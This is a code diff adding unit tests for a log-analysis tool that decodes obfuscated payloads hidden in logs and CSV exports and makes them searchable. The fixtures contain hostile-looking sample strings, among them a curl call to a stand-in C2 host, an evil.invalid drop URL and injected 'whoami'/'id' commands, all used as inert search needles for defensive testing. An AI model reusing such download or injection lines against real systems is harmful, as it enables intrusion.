@@ -9,6 +9,7 @@ import hashlib
 import io
 import json
 import os
+import shutil
 import sqlite3
 import stat
 import subprocess
@@ -774,9 +775,22 @@ class TestPayloadsAndBrowser(unittest.TestCase):
             lines_in = seen_stdins[0].splitlines()
             self.assertEqual(len(lines_in), 2)
             disp0 = lines_in[0].split("\t", 2)[2]
-            self.assertTrue(disp0.endswith(f"powershell -enc {b64_cmd}"), disp0)
+            self.assertIn(f"powershell -enc {b64_cmd}", disp0)
+            self.assertIn("[DECODED: whoami && id > /tmp/check]", disp0)
             self.assertNotIn("dev-uuid-000111222333", disp0)
             self.assertNotIn("Account=", disp0)
+
+            with mock.patch("shutil.which", return_value="/usr/bin/fzf"), mock.patch("subprocess.run", side_effect=fake_run):
+                rc_nod = lh.launch_fzf_browser(
+                    recs,
+                    source_label="defender",
+                    case_sensitive=False,
+                    use_color=False,
+                    focus_col="CommandLine",
+                    decode_b64=False,
+                )
+            self.assertEqual(rc_nod, 0)
+            self.assertNotIn("[DECODED:", seen_stdins[1].splitlines()[0])
 
             cmd0 = seen_cmds[0]
             self.assertTrue(any(a.startswith("--preview=") and "--focus-col CommandLine" in a for a in cmd0), cmd0)
@@ -1029,6 +1043,225 @@ class TestPayloadsAndBrowser(unittest.TestCase):
             finally:
                 conn.close()
             self.assertEqual(hits, [("app01",)])
+
+    def test_search_embedded_payloads_live_load_merge_and_browser(self) -> None:
+        script = os.path.abspath(lh.__file__)
+        # Build 5 distinct obfuscated payloads hiding unique needles
+        b64_nested = base64.b64encode(
+            base64.b64encode(b"echo needle_b64_nested").decode("ascii").encode("ascii")
+        ).decode("ascii")
+        gz_b64 = base64.b64encode(gzip.compress(b"curl http://c2.invalid/needle_gz_drop")).decode("ascii")
+        ps_u16 = base64.b64encode("Write-Host 'needle_ps_u16'".encode("utf-16le")).decode("ascii")
+
+        zip_buf = io.BytesIO()
+        with zipfile.ZipFile(zip_buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+            zf.writestr("META-INF/script.groovy", "println 'needle_zip_member'")
+        zip_b64 = base64.b64encode(zip_buf.getvalue()).decode("ascii")
+
+        url_plain = "GET /search?q=needle%5Furl%5Fplain HTTP/1.1"
+        url_b64_raw = base64.b64encode(b"id; echo needle_url_b64").decode("ascii")
+        url_b64 = f"GET /run?p={url_b64_raw.replace('+', '%2B').replace('/', '%2F').replace('=', '%3D')}"
+
+        # 1. Helper unit checks
+        t_nest, _ = pl.extract_searchable_payload_text(f"d={b64_nested}")
+        self.assertIn("needle_b64_nested", t_nest)
+        t_gz, _ = pl.extract_searchable_payload_text(f"g={gz_b64}")
+        self.assertIn("needle_gz_drop", t_gz)
+        t_ps, _ = pl.extract_searchable_payload_text(f"enc={ps_u16}")
+        self.assertIn("needle_ps_u16", t_ps)
+        t_zip, _ = pl.extract_searchable_payload_text(f"jar={zip_b64}")
+        self.assertIn("needle_zip_member", t_zip)
+        t_url, _ = pl.extract_searchable_payload_text(url_plain)
+        self.assertIn("needle_url_plain", t_url)
+        t_ub64, _ = pl.extract_searchable_payload_text(url_b64)
+        self.assertIn("needle_url_b64", t_ub64)
+        self.assertEqual(pl.extract_searchable_payload_text("plain log message without encodings"), ("", []))
+
+        with tempfile.TemporaryDirectory(prefix="mh_search_pay_") as tmp:
+            log_file = os.path.join(tmp, "app.log")
+            with open(log_file, "w", encoding="utf-8") as lfh:
+                lfh.write(f"2026-12-28 09:00:00 app01 p1={b64_nested}\n")
+                lfh.write(f"2026-12-28 09:01:00 app01 p2={gz_b64}\n")
+                lfh.write(f"2026-12-28 09:02:00 win01 p3={ps_u16}\n")
+                lfh.write(f"2026-12-28 09:03:00 app02 p4={zip_b64}\n")
+                lfh.write(f"2026-12-28 09:04:00 web01 {url_plain}\n")
+                lfh.write(f"2026-12-28 09:05:00 web01 {url_b64}\n")
+                lfh.write("2026-12-28 09:06:00 web01 benign healthcheck OK\n")
+
+            # 2. Live search WITHOUT --search-payloads finds 0 hits; WITH --search-payloads finds all 6
+            cfg_off = lh.SearchConfig(
+                keywords=(
+                    ("needle_b64_nested", False),
+                    ("needle_gz_drop", False),
+                    ("needle_ps_u16", False),
+                    ("needle_zip_member", False),
+                    ("needle_url_plain", False),
+                    ("needle_url_b64", False),
+                ),
+                case_sensitive=False,
+                context=0,
+                max_per_file=0,
+                start_dt=None,
+                end_dt=None,
+                include_undated=True,
+                ts_format="%Y-%m-%d %H:%M:%S",
+                search_payloads=False,
+            )
+            res_off = lh.search_one_file(log_file, "none", os.path.getsize(log_file), cfg_off)
+            self.assertEqual(res_off.match_count, 0)
+
+            cfg_on = lh.SearchConfig(
+                keywords=cfg_off.keywords,
+                case_sensitive=False,
+                context=0,
+                max_per_file=0,
+                start_dt=None,
+                end_dt=None,
+                include_undated=True,
+                ts_format="%Y-%m-%d %H:%M:%S",
+                search_payloads=True,
+            )
+            res_on = lh.search_one_file(log_file, "none", os.path.getsize(log_file), cfg_on)
+            self.assertEqual(res_on.match_count, 6)
+            self.assertEqual(set(res_on.keyword_counts.keys()), {k for k, _ in cfg_off.keywords})
+
+            # 3. Saved CSV & SQLite --load + -k + --search-payloads, and --merge + -k + --search-payloads
+            all_csv = os.path.join(tmp, "all.csv")
+            all_db = os.path.join(tmp, "all.db")
+            lh._write_matches_to_path(res_on.matches, all_csv)
+            lh._write_sqlite_db(all_db, {"total_matches": len(res_on.matches)}, res_on.matches, [])
+
+            filtered_csv = os.path.join(tmp, "filtered_gz.csv")
+            p_ld_csv = subprocess.run(
+                [sys.executable, "-B", script, "--load", all_csv, "-k", "needle_gz_drop", "--search-payloads", "-o", filtered_csv, "--no-tui"],
+                capture_output=True, text=True,
+            )
+            self.assertEqual(p_ld_csv.returncode, 0, p_ld_csv.stderr)
+            loaded_gz = lh.load_records_from_file(filtered_csv)
+            self.assertEqual(len(loaded_gz), 1)
+            self.assertEqual(loaded_gz[0].keyword, "needle_gz_drop")
+
+            filtered_db_csv = os.path.join(tmp, "filtered_zip.csv")
+            p_ld_db = subprocess.run(
+                [sys.executable, "-B", script, "--load", all_db, "-k", "needle_zip_member", "--search-payloads", "-o", filtered_db_csv, "--no-tui"],
+                capture_output=True, text=True,
+            )
+            self.assertEqual(p_ld_db.returncode, 0, p_ld_db.stderr)
+            loaded_zip = lh.load_records_from_file(filtered_db_csv)
+            self.assertEqual(len(loaded_zip), 1)
+            self.assertEqual(loaded_zip[0].keyword, "needle_zip_member")
+
+            merged_out = os.path.join(tmp, "merged_url.csv")
+            p_m = subprocess.run(
+                [sys.executable, "-B", script, "--merge", f"web={all_csv}", "-k", "needle_url_b64", "--search-payloads", "-o", merged_out, "--no-tui"],
+                capture_output=True, text=True,
+            )
+            self.assertEqual(p_m.returncode, 0, p_m.stderr)
+            loaded_m = lh.load_records_from_file(merged_out)
+            self.assertEqual(len(loaded_m), 1)
+            self.assertEqual(loaded_m[0].source, "web")
+            self.assertEqual(loaded_m[0].keyword, "needle_url_b64")
+
+            # 4. launch_fzf_browser(..., search_payloads=True) exposes [DECODED: ...] for live typing
+            seen_cmds = []
+            seen_stdins = []
+
+            def fake_run(cmd, stdin=None, **kwargs):
+                seen_cmds.append(list(cmd))
+                seen_stdins.append(stdin.read() if stdin is not None else "")
+                return subprocess.CompletedProcess(cmd, 0)
+
+            with mock.patch("shutil.which", return_value="/usr/bin/fzf"), mock.patch("subprocess.run", side_effect=fake_run):
+                rc_fzf = lh.launch_fzf_browser(
+                    res_on.matches[:2],
+                    source_label="pay_ui",
+                    case_sensitive=False,
+                    use_color=False,
+                    search_payloads=True,
+                )
+            self.assertEqual(rc_fzf, 0)
+            self.assertTrue(any("--border-label=" in a and "+payloads" in a for a in seen_cmds[0]), seen_cmds[0])
+            in_lines = seen_stdins[0].splitlines()
+            self.assertIn("[DECODED: echo needle_b64_nested]", in_lines[0])
+            self.assertIn("[DECODED: curl http://c2.invalid/needle_gz_drop]", in_lines[1])
+
+            # 5. build_curses_list_rows searches decoded_texts
+            dec_list = [pl.summarize_decoded_payloads(m.line) for m in res_on.matches[:2]]
+            self.assertEqual(lh.build_curses_list_rows(res_on.matches[:2], "needle_gz_drop", decoded_texts=dec_list), [1])
+
+    def test_browse_csv_search_long_rows_case_insensitive_json_escapes_and_predecoded(self) -> None:
+        # Prepare a GZIP+Base64 payload with JSON-escaped '/' and '=' (\u003d)
+        raw_gz_b64 = base64.b64encode(gzip.compress(b"invoke json_escaped_gz_needle")).decode("ascii")
+        json_esc_b64 = raw_gz_b64.replace("/", "\\/").replace("=", "\\u003d")
+        long_pad = "x" * 8000
+        plain_b64 = base64.b64encode(b"echo default_browse_decoded_needle").decode("ascii")
+
+        with tempfile.TemporaryDirectory(prefix="mh_browse_fix_") as tmp:
+            csv_path = os.path.join(tmp, "events.csv")
+            with open(csv_path, "w", encoding="utf-8", newline="") as fh:
+                w = csv.writer(fh)
+                w.writerow(["hostname", "source", "ts", "line", "parsed_output"])
+                # Row 1: word hidden past char 4,000 + lowercase text vs mixed-case query
+                w.writerow(["web01", "nginx", "2026-12-28 10:00:00", f"{long_pad} groovyshell tail_after_8k_needle", ""])
+                # Row 2: normal Base64 payload (must be searchable by default without --search-payloads)
+                w.writerow(["app01", "jboss", "2026-12-28 10:01:00", f"cmd={plain_b64}", ""])
+                # Row 3: JSON-escaped Base64 GZIP + JSON-escaped URL
+                w.writerow(["app02", "jboss", "2026-12-28 10:02:00", f'{{"p":"{json_esc_b64}","u":"https:\\/\\/evil.invalid\\/drop_path"}}', ""])
+                # Row 4: pre-decoded parsed_output column (not inside line)
+                w.writerow(["db01", "mysql", "2026-12-28 10:03:00", "opaque binary event", "decoded_from_csv_col_needle"])
+
+            recs = lh.load_records_from_file(csv_path)
+            self.assertEqual(len(recs), 4)
+            self.assertEqual(recs[3].decoded_text, "decoded_from_csv_col_needle")
+
+            seen_cmds: list[list[str]] = []
+            seen_stdins: list[str] = []
+
+            def fake_run(cmd, stdin=None, **kwargs):
+                seen_cmds.append(list(cmd))
+                seen_stdins.append(stdin.read() if stdin is not None else "")
+                return subprocess.CompletedProcess(cmd, 0)
+
+            with mock.patch("shutil.which", return_value="/usr/bin/fzf"), mock.patch("subprocess.run", side_effect=fake_run):
+                self.assertEqual(
+                    lh.launch_fzf_browser(recs, source_label="csv", case_sensitive=False, use_color=False),
+                    0,
+                )
+                self.assertEqual(
+                    lh.launch_fzf_browser(recs, source_label="csv_cs", case_sensitive=True, use_color=False),
+                    0,
+                )
+
+            self.assertIn("-i", seen_cmds[0])
+            self.assertNotIn("+i", seen_cmds[0])
+            self.assertIn("+i", seen_cmds[1])
+
+            fzf_input = seen_stdins[0]
+            self.assertIn("tail_after_8k_needle", fzf_input)
+            self.assertIn("default_browse_decoded_needle", fzf_input)
+            self.assertIn("json_escaped_gz_needle", fzf_input)
+            self.assertIn("https://evil.invalid/drop_path", fzf_input)
+            self.assertIn("decoded_from_csv_col_needle", fzf_input)
+
+            # Verify directly against real fzf binary when available
+            if shutil.which("fzf"):
+                for query, expected_idx in (
+                    ("tail_after_8k_needle", "1\t"),
+                    ("GroovyShell", "1\t"),
+                    ("default_browse_decoded_needle", "2\t"),
+                    ("json_escaped_gz_needle", "3\t"),
+                    ("https://evil.invalid/drop_path", "3\t"),
+                    ("decoded_from_csv_col_needle", "4\t"),
+                ):
+                    p = subprocess.run(
+                        ["fzf", "--delimiter=\t", "--with-nth=3..", "-i", "--exact", f"--filter={query}"],
+                        input=fzf_input, text=True, capture_output=True,
+                    )
+                    self.assertEqual(p.returncode, 0, f"fzf failed for query={query!r}: {p.stderr}")
+                    self.assertTrue(
+                        p.stdout.startswith(expected_idx),
+                        f"query={query!r} matched {p.stdout!r}, expected prefix {expected_idx!r}",
+                    )
 
 
 if __name__ == "__main__":
